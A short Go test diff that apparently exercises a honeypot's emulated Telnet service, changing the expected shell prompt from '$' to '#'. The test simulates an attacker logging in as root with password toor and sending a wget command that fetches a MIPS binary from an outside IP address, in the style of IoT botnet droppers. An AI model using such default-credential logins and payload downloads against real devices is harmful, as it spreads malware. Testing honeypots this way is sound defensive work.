@@ -360,9 +360,9 @@ func TestFTPAndTelnetNormalizedAuthAndArtifacts(t *testing.T) {
 	_, _ = tConn.Write([]byte("root\r\n"))
 	_, _ = tr.ReadString(':')
 	_, _ = tConn.Write([]byte("toor\r\n"))
-	_, _ = tr.ReadString('$')
+	_, _ = tr.ReadString('#')
 	_, _ = tConn.Write([]byte("wget http://198.51.100.88/mips.bin\r\n"))
-	_, _ = tr.ReadString('$')
+	_, _ = tr.ReadString('#')
 	_, _ = tConn.Write([]byte("exit\r\n"))
 
 	telCred := waitType(t, telEvents, "telnet.credential")
